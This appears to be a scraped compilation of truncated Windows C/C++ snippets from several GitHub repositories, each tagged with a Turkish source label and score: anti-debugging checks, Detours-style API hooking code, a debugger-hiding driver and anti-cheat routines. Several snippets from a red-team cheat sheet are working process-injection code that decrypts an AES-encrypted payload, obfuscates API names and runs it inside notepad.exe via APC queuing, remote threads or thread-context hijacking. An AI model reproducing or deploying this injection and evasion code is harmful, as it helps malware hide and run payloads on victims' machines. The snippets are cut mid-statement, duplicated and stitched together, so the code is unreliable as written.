@@ -1,0 +1,1917 @@
+// ------------------------------------------------------------------
+// KAYNAK: github.com/ayoubfaouzi/al-khaser (puan 1419.5)
+Checks if the BeingDebugged flag is set in the Process Environment Block (PEB).
+	This is effectively the same code that IsDebuggerPresent() executes internally.
+	The PEB pointer is fetched from DWORD FS:[0x30] on x86_32 and QWORD GS:[0x60] on x86_64.
+
+Arguments:
+
+	None
+
+Return Value:
+
+	TRUE - if debugger was detected
+	FALSE - otherwise
+--*/
+{
+#if defined (ENV64BIT)
+	PPEB pPeb = (PPEB)__readgsqword(0x60);
+
+#elif defined(ENV32BIT)
+	PPEB pPeb = (PPEB)__readfsdword(0x30);
+
+#endif
+
+	return pPeb->BeingDebugged == 1;
+}
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/ayoubfaouzi/al-khaser (puan 1419.5)
+Calls the IsDebuggerPresent() API. This function is part of the
+	Win32 Debugging API and it returns TRUE if a user mode debugger
+	is present. Internally, it simply returns the value of the
+	PEB->BeingDebugged flag.
+
+Arguments:
+
+	None
+
+Return Value:
+
+	TRUE - if debugger was detected
+	FALSE - otherwise
+--*/
+{
+	return IsDebuggerPresent();
+}
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/ayoubfaouzi/al-khaser (puan 1419.5)
+BOOL MemoryBreakpoints_PageGuard()
+{
+	UCHAR *pMem = NULL;
+	SYSTEM_INFO SystemInfo = { 0 };
+	DWORD OldProtect = 0;
+	PVOID pAllocation = NULL; // Get the page size for the system 
+
+	// Retrieves information about the current system.
+	GetSystemInfo(&SystemInfo);
+
+	// Allocate memory 
+	pAllocation = VirtualAlloc(NULL, SystemInfo.dwPageSize, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+	if (pAllocation == NULL)
+		return FALSE;
+
+	// Write a ret to the buffer (opcode 0xc3)
+	RtlFillMemory(pAllocation, 1, 0xC3);
+
+	// Make the page a guard page         
+	if (VirtualProtect(pAllocation, SystemInfo.dwPageSize, PAGE_EXECUTE_READWRITE | PAGE_GUARD, &OldProtect) == 0)
+		return FALSE;
+
+	__try
+	{
+		((void(*)())pAllocation)(); // Exception or execution, which shall it be :D?
+	}
+	__except (GetExceptionCode() == STATUS_GUARD_PAGE_VIOLATION ? EXCEPTION_EXECUTE_HANDLER : EXCEPTION_CONTINUE_SEARCH)
+	{
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/ayoubfaouzi/al-khaser (puan 1419.5)
+bool ModuleBoundsHookCheckSingle(HMODULE dll, char* apiList)
+{
+	MODULEINFO moduleInfo;
+	if (GetModuleInformation(GetCurrentProcess(), dll, &moduleInfo, sizeof(MODULEINFO)) == FALSE)
+	{
+		// todo: error condition
+		return FALSE;
+	}
+
+	PVOID moduleBottom = moduleInfo.lpBaseOfDll;
+	PVOID moduleTop = reinterpret_cast<PVOID>((reinterpret_cast<unsigned char*>(moduleBottom) + moduleInfo.SizeOfImage));
+
+	char* currentAPI = NULL;
+	char* nextAPI = NULL;
+	currentAPI = strtok_s(apiList, " ", &nextAPI);
+
+	bool foundHook = false;
+
+	while (currentAPI != NULL)
+	{
+		PVOID procAddr = GetProcAddress(dll, currentAPI);
+		if (procAddr != NULL)
+		{
+			if (procAddr < moduleBottom || procAddr >= moduleTop)
+			{
+				foundHook = true;
+				//printf("Caught hook on API '%s'\n", currentAPI);
+			}
+		}
+
+		currentAPI = strtok_s(NULL, " ", &nextAPI);
+	}
+
+	return foundHook;
+}
+
+BOOL ModuleBoundsHookCheck()
+{
+	bool foundHook
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/ayoubfaouzi/al-khaser (puan 1419.5)
+BOOL ModuleBoundsHookCheck()
+{
+	bool foundHook = ModuleBoundsHookCheckSingle(LoadLibrary(_T("kernel32.dll")), apis_kernel32) &&
+		ModuleBoundsHookCheckSingle(LoadLibrary(_T("ntdll.dll")), apis_ntdll) &&
+		ModuleBoundsHookCheckSingle(LoadLibrary(_T("user32.dll")), apis_user32);
+
+	return foundHook ? TRUE : FALSE;
+}
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/ayoubfaouzi/al-khaser (puan 1419.5)
+fetched via the WoW64 Thread Environment Block (TEB) at FS:[0x18]-0x2000.
+
+Arguments:
+
+	None
+
+Return Value:
+
+	TRUE - if debugger was detected
+	FALSE - otherwise
+--*/
+{
+	PDWORD pNtGlobalFlag = NULL, pNtGlobalFlagWoW64 = NULL;
+
+#if defined (ENV64BIT)
+	pNtGlobalFlag = (PDWORD)(__readgsqword(0x60) + 0xBC);
+
+#elif defined(ENV32BIT)
+	/* NtGlobalFlags for real 32-bits OS */
+	BYTE* _teb32 = (BYTE*)__readfsdword(0x18);
+	DWORD _peb32 = *(DWORD*)(_teb32 + 0x30);
+	pNtGlobalFlag = (PDWORD)(_peb32 + 0x68);
+
+	if (IsWoW64())
+	{
+		/* In Wow64, there is a separate PEB for the 32-bit portion and the 64-bit portion
+		which we can double-check */
+		
+		BYTE* _teb64 = (BYTE*)__readfsdword(0x18) - 0x2000;
+		DWORD64 _peb64 = *(DWORD64*)(_teb64 + 0x60);
+		pNtGlobalFlagWoW64 = (PDWORD)(_peb64 + 0xBC);
+	}
+#endif
+
+	BOOL normalDetected = pNtGlobalFlag && *pNtGlobalFlag & 0x00000070;
+	BOOL wow64Detected = pNtGlobalFl
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/0xjs/redteaming_cheatsheet (puan 1141.0)
+int InjectAPC(int pid, HANDLE hProc, unsigned char * payl, unsigned int payl_len) {
+
+	HANDLE hThread = NULL;
+	LPVOID pRemoteCode = NULL;
+	CONTEXT ctx;
+
+	// find a thread in target process
+	hThread = FindThread(pid);
+	if (hThread == NULL) {
+		printf("Error, hijack unsuccessful.\n");
+		return -1;
+	}
+
+	// Decrypt and inject payl
+	AESDecrypt((char *) payl, payl_len, (char *) key, sizeof(key));	
+
+	// perform payl injection
+	pRemoteCode = VirtualAllocEx(hProc, NULL, payl_len, MEM_COMMIT, PAGE_EXECUTE_READ);
+	WriteProcessMemory(hProc, pRemoteCode, (PVOID) payl, (SIZE_T) payl_len, (SIZE_T *) NULL);
+
+	// execute the payl by adding async procedure call (APC) object to thread's APC queue
+	QueueUserAPC((PAPCFUNC)pRemoteCode, hThread, NULL);
+	
+	return 0;
+}
+
+int main(void) {
+    
+	int pid = 0;
+    HANDLE hProc = NULL;
+
+	pid = FindTarget("notepad.exe");
+
+	if (pid) {
+		printf("Notepad.exe PID = %d\n", p
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/0xjs/redteaming_cheatsheet (puan 1141.0)
+int InjectVIEW(HANDLE hProc, unsigned char * payl, unsigned int payl_len) {
+
+	HANDLE hSection = NULL;
+	PVOID pLocalView = NULL, pRemoteView = NULL;
+	HANDLE hThread = NULL;
+	CLIENT_ID cid;
+
+	// create memory section
+	NtCreateSection_t pNtCreateSection = (NtCreateSection_t) GetProcAddress(GetModuleHandle("NTDLL.DLL"), "NtCreateSection");
+	if (pNtCreateSection == NULL)
+		return -2;
+	pNtCreateSection(&hSection, SECTION_ALL_ACCESS, NULL, (PLARGE_INTEGER) &payl_len, PAGE_EXECUTE_READWRITE, SEC_COMMIT, NULL);
+
+	// create local section view
+	NtMapViewOfSection_t pNtMapViewOfSection = (NtMapViewOfSection_t) GetProcAddress(GetModuleHandle("NTDLL.DLL"), "NtMapViewOfSection");
+	if (pNtMapViewOfSection == NULL)
+		return -2;
+	pNtMapViewOfSection(hSection, GetCurrentProcess(), &pLocalView, NULL, NULL, NULL, (SIZE_T *) &payl_len, ViewUnmap, NULL, PAGE_READWRITE);
+
+	// throw the payl into the section
+	me
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/0xjs/redteaming_cheatsheet (puan 1141.0)
+int Inject(HANDLE hProc, unsigned char * payl, unsigned int len) {
+
+        LPVOID pRemoteCode = NULL;
+        HANDLE hThread = NULL;
+  
+        pRemoteCode = VirtualAllocEx(hProc, NULL, len, MEM_COMMIT, PAGE_EXECUTE_READ);
+        WriteProcessMemory(hProc, pRemoteCode, (PVOID)payl, (SIZE_T)len, (SIZE_T *)NULL);
+        
+        hThread = CreateRemoteThread(hProc, NULL, 0, pRemoteCode, NULL, 0, NULL);
+        if (hThread != NULL) {
+                WaitForSingleObject(hThread, 500);
+                CloseHandle(hThread);
+                return 0;
+        }
+        return -1;
+}
+
+
+int main(void) {
+    
+	int pid = 0;
+    HANDLE hProc = NULL;
+
+	pid = FindTarget("notepad.exe");
+
+	if (pid) {
+		printf("Notepad.exe PID = %d\n", pid);
+
+		// try to open target process
+		hProc = OpenProcess( PROCESS_CREATE_THREAD | PROCESS_QUERY_INFORMATION | 
+						PROCESS_VM_OPERATION | PROCESS_VM_READ | PROCESS_VM
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/0xjs/redteaming_cheatsheet (puan 1141.0)
+int InjectCTX(int pid, HANDLE hProc, unsigned char * payl, unsigned int payl_len) {
+
+	HANDLE hThread = NULL;
+	LPVOID pRemoteCode = NULL;
+	CONTEXT ctx;
+
+	// find a thread in target process
+	hThread = FindThread(pid);
+	if (hThread == NULL) {
+		printf("Error, hijack unsuccessful.\n");
+		return -1;
+	}
+
+	// Decrypt payl
+	AESDecrypt((char *) payl, payl_len, (char *) key, sizeof(key));
+	
+	// perform payl injection
+	pRemoteCode = VirtualAllocEx(hProc, NULL, payl_len, MEM_COMMIT, PAGE_EXECUTE_READ);
+	WriteProcessMemory(hProc, pRemoteCode, (PVOID) payl, (SIZE_T) payl_len, (SIZE_T *) NULL);
+
+	// execute the payl by hijacking a thread in target process
+	SuspendThread(hThread);	
+	ctx.ContextFlags = CONTEXT_FULL;
+	GetThreadContext(hThread, &ctx);
+#ifdef _M_IX86 
+	ctx.Eip = (DWORD_PTR) pRemoteCode;
+#else
+	ctx.Rip = (DWORD_PTR) pRemoteCode;
+#endif
+	SetThreadContext(hThread, &ctx);
+	
+	return ResumeThread
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/0xjs/redteaming_cheatsheet (puan 1141.0)
+int InjectVIEW(HANDLE hProc, unsigned char * payl, unsigned int payl_len) {
+
+	HANDLE hSection = NULL;
+	PVOID pLocalView = NULL, pRemoteView = NULL;
+	HANDLE hThread = NULL;
+	CLIENT_ID cid;
+	
+	// Get handles and pointer to normal GetModuleHandle with our hlpGetProcAddress from helpers.h
+	GetModuleHandleA_t pGetModuleHandleA = (GetModuleHandleA_t) hlpGetProcAddress(hlpGetModuleHandle(L"KERNEL32.DLL"), "GetModuleHandleA");
+	GetProcAddress_t pGetProcAddress = (GetProcAddress_t) hlpGetProcAddress(hlpGetModuleHandle(L"KERNEL32.DLL"), "GetProcAddress");
+	
+	// AES decrypt windows API strings
+	AESDecrypt((char *) sNtCreateSection, sizeof(sNtCreateSection), (char *) k, sizeof(k));
+	AESDecrypt((char *) sNtMapViewOfSection, sizeof(sNtMapViewOfSection), (char *) k, sizeof(k));
+	AESDecrypt((char *) sRtlCreateUserThread, sizeof(sRtlCreateUserThread), (char *) k, sizeof(k));
+	AESDecrypt((char *) smemcpy,
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/0xjs/redteaming_cheatsheet (puan 1141.0)
+int InjectVIEW(HANDLE hProc, unsigned char * payload, unsigned int payload_len) {
+
+	HANDLE hSection = NULL;
+	PVOID pLocalView = NULL, pRemoteView = NULL;
+	HANDLE hThread = NULL;
+	CLIENT_ID cid;
+	
+	// Get handles and pointer to normal GetModuleHandle with our hlpGetProcAddress from helpers.h
+	GetModuleHandleA_t pGetModuleHandleA = (GetModuleHandleA_t) hlpGetProcAddress(hlpGetModuleHandle(L"KERNEL32.DLL"), "GetModuleHandleA");
+	GetProcAddress_t pGetProcAddress = (GetProcAddress_t) hlpGetProcAddress(hlpGetModuleHandle(L"KERNEL32.DLL"), "GetProcAddress");
+	
+	// grouping the method for getting the pointers to the API's doesn't work for some reason. Weird behavior!
+	
+	// create memory section
+	NtCreateSection_t pNtCreateSection = (NtCreateSection_t) pGetProcAddress(pGetModuleHandleA((char *) sNdll), (char *) sNtCreateSection);
+	if (pNtCreateSection == NULL)
+		return -2;
+	pNtCreateSection(&hSec
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/apriorit/apihookinglibraries (puan 1024.0)
+static void RPC_ENTRY Catch_I_RpcRequestMutex(I_RPC_MUTEX * Mutex)
+{
+    CRouteTime rt(E_I_RpcRequestMutex);
+    Real_I_RpcRequestMutex(Mutex);
+}
+
+static void RPC_ENTRY Catch_I_RpcClearMutex(I_RPC_MUTEX Mutex)
+{
+    CRouteTime rt(E_I_RpcClearMutex);
+    Real_I_RpcClearMutex(Mutex);
+}
+
+static void * RPC_ENTRY Catch_I_RpcAllocate(unsigned int Size)
+{
+    CRouteTime rt(E_I_RpcAllocate);
+    return Real_I_RpcAllocate(Size);
+}
+
+static void RPC_ENTRY Catch_I_RpcFree(void * Object)
+{
+    CRouteTime rt(E_I_RpcFree);
+    Real_I_RpcFree(Object);
+}
+
+static void RPC_ENTRY Catch_I_RpcPauseExecution(unsigned long Milliseconds)
+{
+    CRouteTime rt(E_I_RpcPauseExecution);
+    Real_I_RpcPauseExecution(Milliseconds);
+}
+
+#if _MSC_VER < 1300
+static RPC_STATUS RPC_ENTRY Catch_I_RpcMonitorAssociation(RPC_BINDING_HANDLE Handle,
+                                                          PRPC_RUNDOWN RundownRouti
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/apriorit/apihookinglibraries (puan 1024.0)
+static void RPC_ENTRY Catch_I_RpcClearMutex(I_RPC_MUTEX Mutex)
+{
+    CRouteTime rt(E_I_RpcClearMutex);
+    Real_I_RpcClearMutex(Mutex);
+}
+
+static void * RPC_ENTRY Catch_I_RpcAllocate(unsigned int Size)
+{
+    CRouteTime rt(E_I_RpcAllocate);
+    return Real_I_RpcAllocate(Size);
+}
+
+static void RPC_ENTRY Catch_I_RpcFree(void * Object)
+{
+    CRouteTime rt(E_I_RpcFree);
+    Real_I_RpcFree(Object);
+}
+
+static void RPC_ENTRY Catch_I_RpcPauseExecution(unsigned long Milliseconds)
+{
+    CRouteTime rt(E_I_RpcPauseExecution);
+    Real_I_RpcPauseExecution(Milliseconds);
+}
+
+#if _MSC_VER < 1300
+static RPC_STATUS RPC_ENTRY Catch_I_RpcMonitorAssociation(RPC_BINDING_HANDLE Handle,
+                                                          PRPC_RUNDOWN RundownRoutine,
+                                                          void * Context)
+{
+    CRouteTime rt(E_I_RpcMonitorAssociation);
+    return Real_I_Rpc
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/apriorit/apihookinglibraries (puan 1024.0)
+static RPC_STATUS RPC_ENTRY Catch_I_RpcMonitorAssociation(RPC_BINDING_HANDLE Handle,
+                                                          PRPC_RUNDOWN RundownRoutine,
+                                                          void * Context)
+{
+    CRouteTime rt(E_I_RpcMonitorAssociation);
+    return Real_I_RpcMonitorAssociation(Handle, RundownRoutine, Context);
+}
+
+static RPC_STATUS RPC_ENTRY Catch_I_RpcStopMonitorAssociation(RPC_BINDING_HANDLE Handle)
+{
+    CRouteTime rt(E_I_RpcStopMonitorAssociation);
+    return Real_I_RpcStopMonitorAssociation(Handle);
+}
+#endif
+
+static STDMETHODIMP Catch_IPing_Ping(IPing *pip)
+{
+    HRESULT hr;
+    InterlockedIncrement(&s_nInCall);
+    {
+        CRouteTime rt(E_Proxy);
+        hr = pip->Ping();
+    }
+    InterlockedDecrement(&s_nInCall);
+    return hr;
+}
+
+static STDMETHODIMP Catch_IPing_PingToServer(IPing *pip, LPSTR pszString)
+{
+    HRESULT hr;
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/apriorit/apihookinglibraries (puan 1024.0)
+static RPC_STATUS RPC_ENTRY Catch_I_RpcStopMonitorAssociation(RPC_BINDING_HANDLE Handle)
+{
+    CRouteTime rt(E_I_RpcStopMonitorAssociation);
+    return Real_I_RpcStopMonitorAssociation(Handle);
+}
+#endif
+
+static STDMETHODIMP Catch_IPing_Ping(IPing *pip)
+{
+    HRESULT hr;
+    InterlockedIncrement(&s_nInCall);
+    {
+        CRouteTime rt(E_Proxy);
+        hr = pip->Ping();
+    }
+    InterlockedDecrement(&s_nInCall);
+    return hr;
+}
+
+static STDMETHODIMP Catch_IPing_PingToServer(IPing *pip, LPSTR pszString)
+{
+    HRESULT hr;
+    InterlockedIncrement(&s_nInCall);
+    {
+        CRouteTime rt(E_Proxy);
+        hr = pip->PingToServer(pszString);
+    }
+    InterlockedDecrement(&s_nInCall);
+    return hr;
+}
+
+static STDMETHODIMP Catch_IPing_PingToClient(IPing *pip, LPSTR *ppszString)
+{
+    HRESULT hr;
+    InterlockedIncrement(&s_nInCall);
+    {
+        CRouteTime rt(E_Proxy);
+        hr = pip->Ping
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/apriorit/apihookinglibraries (puan 1024.0)
+int TestDetourCopyInstruction(PBYTE pbSrcInstruction, PCHAR pszFunction)
+{
+    PBYTE pbSrc = pbSrcInstruction;
+    ULONG nIns = 0;
+
+    if (pszFunction) {
+        printf("%s:\n", pszFunction);
+    }
+    for (; nIns < 4096; nIns++) {
+        BYTE rbDst[128];
+        PVOID pbDstPool = (PVOID)(rbDst + sizeof(rbDst));
+        LONG lExtra = 0;
+        PVOID pbTarget = NULL;
+        ULONG cbStep = (ULONG)((PBYTE)DetourCopyInstruction(rbDst, &pbDstPool, pbSrc,
+                                                            &pbTarget, &lExtra) - pbSrc);
+
+        printf("    %p:", pbSrc);
+        DumpMemoryFragment(rbDst, cbStep, 10);
+        printf(" ");
+        DumpMemoryFragment(rbDst, cbStep, 10);
+        if (pbTarget) {
+            if (pbTarget == DETOUR_INSTRUCTION_TARGET_DYNAMIC) {
+                printf("  Dynamic\n");
+            }
+            else {
+                printf(" %p%c\n", pbTarge
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/apriorit/apihookinglibraries (puan 1024.0)
+VOID DetourAssertMessage(CONST PCHAR szMsg, CONST PCHAR szFile, DWORD nLine)
+{
+    printf("ASSERT(%s) failed in %s, line %ld.", szMsg, szFile, nLine);
+}
+
+
+
+static BOOL CALLBACK ExportCallback(PVOID pContext,
+                                    ULONG nOrdinal,
+                                    LPCSTR pszSymbol,
+                                    PVOID pbTarget)
+{
+    (void)pContext;
+
+    printf("    %7ld      %p %-30s\n",
+           (ULONG)nOrdinal,
+           pbTarget,
+           pszSymbol ? pszSymbol : "[NONAME]");
+    return TRUE;
+}
+
+BOOL DumpFile(PCHAR pszPath)
+{
+    HINSTANCE hInst = LoadLibraryA(pszPath);
+    if (hInst == NULL) {
+        printf("Unable to load %s: Error %ld\n", pszPath, GetLastError());
+        return FALSE;
+    }
+
+    printf("%s @ %p\n", pszPath, hInst);
+
+    PVOID pbEntry = DetourGetEntryPoint(hInst);
+    printf("  EntryPoint: %p\n", pbEntry);
+
+    printf("
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/bladetools/scimitar (puan 1014.0)
+VOID DetourAssertMessage(CONST PCHAR szMsg, CONST PCHAR szFile, DWORD nLine)
+{
+    printf("ASSERT(%s) failed in %s, line %d.", szMsg, szFile, nLine);
+}
+
+
+
+static BOOL CALLBACK ExportCallback(PVOID pContext,
+                                    ULONG nOrdinal,
+                                    LPCSTR pszSymbol,
+                                    PVOID pbTarget)
+{
+    (void)pContext;
+
+    printf("    %7d      %p %-30s\n",
+           (ULONG)nOrdinal,
+           pbTarget,
+           pszSymbol ? pszSymbol : "[NONAME]");
+    return TRUE;
+}
+
+BOOL DumpFile(PCHAR pszPath)
+{
+    HINSTANCE hInst = LoadLibraryA(pszPath);
+    if (hInst == NULL) {
+        printf("Unable to load %s: Error %d\n", pszPath, GetLastError());
+        return FALSE;
+    }
+
+    printf("%s @ %p\n", pszPath, hInst);
+
+    PVOID pbEntry = DetourGetEntryPoint(hInst);
+    printf("  EntryPoint: %p\n", pbEntry);
+
+    printf("    Ord
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/air14/hyperhide (puan 950.0)
+PLUG_EXPORT void CBPAUSEDEBUG(CBTYPE cbType, PLUG_CB_PAUSEDEBUG* info) 
+{
+    if (g_HyperHideDrv->GetDriverHandleValue() != INVALID_HANDLE_VALUE)
+        g_HyperHideDrv->CallDriver(IOCTL_PROCESS_STOPPED);
+    Paused = TRUE;
+}
+
+PLUG_EXPORT void CBRESUMEDEBUG(CBTYPE cbType, PLUG_CB_RESUMEDEBUG* info)
+{
+    if (g_HyperHideDrv->GetDriverHandleValue() != INVALID_HANDLE_VALUE)
+        g_HyperHideDrv->CallDriver(IOCTL_PROCESS_RESUMED);
+    Paused = FALSE;
+}
+
+void DebugLoop(CBTYPE cbType, void* callbackInfo) 
+{
+    PLUG_CB_DEBUGEVENT* de = (PLUG_CB_DEBUGEVENT*)callbackInfo;
+    DEBUG_EVENT* DebugEvent = de->DebugEvent;
+
+    if (g_Settings->GetCurrentProfile().ClearHeapFlags == TRUE)
+    {
+        if (PebFix == TRUE)
+        {
+            g_HyperHideDrv->CallDriver(IOCTL_SET_PEB_DEBUGGER_FLAG);
+            PebFix = FALSE;
+        }
+        
+        if (DebugEvent->u.LoadDll.lpBaseOfDll == NtdllMo
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/air14/hyperhide (puan 950.0)
+PLUG_EXPORT void CBRESUMEDEBUG(CBTYPE cbType, PLUG_CB_RESUMEDEBUG* info)
+{
+    if (g_HyperHideDrv->GetDriverHandleValue() != INVALID_HANDLE_VALUE)
+        g_HyperHideDrv->CallDriver(IOCTL_PROCESS_RESUMED);
+    Paused = FALSE;
+}
+
+void DebugLoop(CBTYPE cbType, void* callbackInfo) 
+{
+    PLUG_CB_DEBUGEVENT* de = (PLUG_CB_DEBUGEVENT*)callbackInfo;
+    DEBUG_EVENT* DebugEvent = de->DebugEvent;
+
+    if (g_Settings->GetCurrentProfile().ClearHeapFlags == TRUE)
+    {
+        if (PebFix == TRUE)
+        {
+            g_HyperHideDrv->CallDriver(IOCTL_SET_PEB_DEBUGGER_FLAG);
+            PebFix = FALSE;
+        }
+        
+        if (DebugEvent->u.LoadDll.lpBaseOfDll == NtdllModule)
+        {
+            g_HyperHideDrv->SetTargetPid(DebugEvent->dwProcessId);
+            g_HyperHideDrv->CallDriver(IOCTL_CLEAR_PEB_DEBUGGER_FLAG);
+            PebFix = TRUE;
+        }
+    }
+
+    switch (DebugEvent->dwDeb
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/air14/hyperhide (puan 950.0)
+void DebugLoop(CBTYPE cbType, void* callbackInfo) 
+{
+    PLUG_CB_DEBUGEVENT* de = (PLUG_CB_DEBUGEVENT*)callbackInfo;
+    DEBUG_EVENT* DebugEvent = de->DebugEvent;
+
+    if (g_Settings->GetCurrentProfile().ClearHeapFlags == TRUE)
+    {
+        if (PebFix == TRUE)
+        {
+            g_HyperHideDrv->CallDriver(IOCTL_SET_PEB_DEBUGGER_FLAG);
+            PebFix = FALSE;
+        }
+        
+        if (DebugEvent->u.LoadDll.lpBaseOfDll == NtdllModule)
+        {
+            g_HyperHideDrv->SetTargetPid(DebugEvent->dwProcessId);
+            g_HyperHideDrv->CallDriver(IOCTL_CLEAR_PEB_DEBUGGER_FLAG);
+            PebFix = TRUE;
+        }
+    }
+
+    switch (DebugEvent->dwDebugEventCode)
+    {
+        case CREATE_PROCESS_DEBUG_EVENT:
+        {
+            if (DebugEvent->u.CreateProcessInfo.lpStartAddress == NULL)
+            {
+                if (Attached == TRUE && BeingDebuggedCleared == FALSE &&
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/air14/hyperhide (puan 950.0)
+NTSTATUS DrvIOCTLDispatcher(_In_ PDEVICE_OBJECT DeviceObject, _In_ PIRP Irp)
+{
+	UNREFERENCED_PARAMETER(DeviceObject);
+	PIO_STACK_LOCATION Stack = IoGetCurrentIrpStackLocation(Irp);
+	NTSTATUS Status = STATUS_SUCCESS;
+
+	switch (Stack->Parameters.DeviceIoControl.IoControlCode)
+	{
+		case IOCTL_ADD_HIDER_ENTRY:
+		{
+			ULONG* Pid = (ULONG*)Irp->AssociatedIrp.SystemBuffer;
+			if (Hider::CreateEntry(IoGetCurrentProcess(), PidToProcess(*Pid)) == FALSE)
+				Status = STATUS_UNSUCCESSFUL;
+			else
+				g_HyperHide.NumberOfActiveDebuggers++;
+			break;
+		}
+
+		case IOCTL_REMOVE_HIDER_ENTRY:
+		{
+			ULONG* Pid = (ULONG*)Irp->AssociatedIrp.SystemBuffer;
+			if (Hider::RemoveEntry(PidToProcess(*Pid)) == FALSE)
+				Status = STATUS_UNSUCCESSFUL;
+			else
+				g_HyperHide.NumberOfActiveDebuggers--;
+			break;
+		}
+
+		case IOCTL_HIDE_FROM_SYSCALL:
+		{
+			PHIDE_INFO HideInfo = (PHIDE_INFO)Irp->AssociatedIrp.SystemBuff
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/air14/hyperhide (puan 950.0)
+BOOLEAN IsDebuggerProcess(PEPROCESS TargetProcess)
+	{
+		BOOLEAN Status = FALSE;
+		if (TargetProcess == NULL)
+		{
+			LogError("Target process equal null");
+			return Status;
+		}
+
+		KeAcquireGuardedMutex(&HiderMutex);
+
+		PLIST_ENTRY Current = HiddenProcessesHead.Flink;
+		while (Current != &HiddenProcessesHead)
+		{
+			PHIDDEN_PROCESS HiddenProcess = (PHIDDEN_PROCESS)CONTAINING_RECORD(Current, HIDDEN_PROCESS, HiddenProcessesList);
+			Current = Current->Flink;
+
+			if (HiddenProcess->DebuggerProcess == TargetProcess)
+			{
+				Status = TRUE;
+				break;
+			}
+		}
+
+		KeReleaseGuardedMutex(&HiderMutex);
+		return Status;
+	}
+
+	BOOLEAN IsHidden(PEPROCESS TargetProcess, HIDE_TYPE HideType)
+	{
+		BOOLEAN Status = FALSE;
+		if (HideType >= HIDE_LAST)
+		{
+			LogError("Wrong hide type");
+			return Status;
+		}
+
+		KeAcquireGuardedMutex(&HiderMutex);
+
+		PLIST_ENTRY Current = HiddenProcessesHead.Flink;
+		while
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/air14/hyperhide (puan 950.0)
+NTSTATUS NTAPI HookedNtQueryInformationProcess(
+	HANDLE           ProcessHandle,
+	PROCESSINFOCLASS ProcessInformationClass,
+	PVOID            ProcessInformation,
+	ULONG            ProcessInformationLength,
+	PULONG           ReturnLength
+)
+{
+	if (ExGetPreviousMode() == UserMode &&
+		Hider::IsHidden(IoGetCurrentProcess(),HIDE_NT_QUERY_INFORMATION_PROCESS) == TRUE &&
+		(ProcessInformationClass == ProcessDebugObjectHandle || ProcessInformationClass == ProcessDebugPort ||
+		 ProcessInformationClass == ProcessDebugFlags || ProcessInformationClass == ProcessBreakOnTermination ||
+		 ProcessInformationClass == ProcessBasicInformation || ProcessInformationClass == ProcessIoCounters ||
+		 ProcessInformationClass == ProcessHandleTracing)
+		)
+	{
+		__try
+		{
+			if (ProcessInformationLength != 0)
+				ProbeForRead(ProcessInformation, ProcessInformationLength, 4);
+
+			if (ReturnLength != 0)
+				ProbeForW
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/alsch092/ultimateanticheat (puan 945.0)
+void AddDetectionFunction(Func func) //define detection functions in the subclass, `DebuggerDetections`, then add them to the list using this func
+        {
+            std::lock_guard<std::mutex> lock(this->DetectionRoutineMutex);
+            DetectionFunctionList.emplace_back(func);
+        }
+
+        void RunDetectionFunctions()  //run all detection functions
+        {
+            std::lock_guard<std::mutex> lock(this->DetectionRoutineMutex);
+            
+            for (const auto& func : this->DetectionFunctionList)
+            {
+                DetectionFlags DetectedMethod = NONE;
+
+                if (DetectedMethod = func()) //call the debugger detection method
+                {
+                    if (DetectedMethod > EXECUTION_ERROR)
+                    {
+                        this->AddFlagged(DetectedMethod);
+
+                        if (this->Ev
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/alsch092/ultimateanticheat (puan 945.0)
+void RunDetectionFunctions()  //run all detection functions
+        {
+            std::lock_guard<std::mutex> lock(this->DetectionRoutineMutex);
+            
+            for (const auto& func : this->DetectionFunctionList)
+            {
+                DetectionFlags DetectedMethod = NONE;
+
+                if (DetectedMethod = func()) //call the debugger detection method
+                {
+                    if (DetectedMethod > EXECUTION_ERROR)
+                    {
+                        this->AddFlagged(DetectedMethod);
+
+                        if (this->EvidenceManager != nullptr)
+                            this->EvidenceManager->AddFlagged(DetectedMethod);
+
+                        Logger::logf(Info, "Debugger flag detected: %d", DetectedMethod); //optionally, iterate over DetectedMethods list if you want a more granular logging 
+                    }
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/alsch092/ultimateanticheat (puan 945.0)
+void Protect() 
+    {
+        SIZE_T viewSize = 0;
+        LARGE_INTEGER sectionOffset = {};
+        NTSTATUS ntstatus = NtUnmapViewOfSection(NtCurrentProcess(), pViewBase); // unmap original view
+
+        ntstatus = NtMapViewOfSection(hSection, NtCurrentProcess(), &pViewBase, 0, 0, &sectionOffset, &viewSize, ViewUnmap, SEC_NO_CHANGE, PAGE_EXECUTE_READ); //map with SEC_NO_CHANGE and use PAGE_EXECUTE_READ
+        if (!NT_SUCCESS(ntstatus))
+        {
+            throw std::runtime_error("Failed to remap view as protected");
+        }
+    }
+
+    ~ProtectedMemory() // unmap view of section
+    {
+        if (hSection && hSection != INVALID_HANDLE_VALUE)
+        {
+            CloseHandle(hSection);
+            hSection = INVALID_HANDLE_VALUE; //since we call the destructor explicitly if modifying the protected classes values, make sure a "double closehandle" doesnt occur
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/alsch092/ultimateanticheat (puan 945.0)
+token_type scan_string()
+    {
+        // reset token_buffer (ignore opening quote)
+        reset();
+
+        // we entered the function by reading an open quote
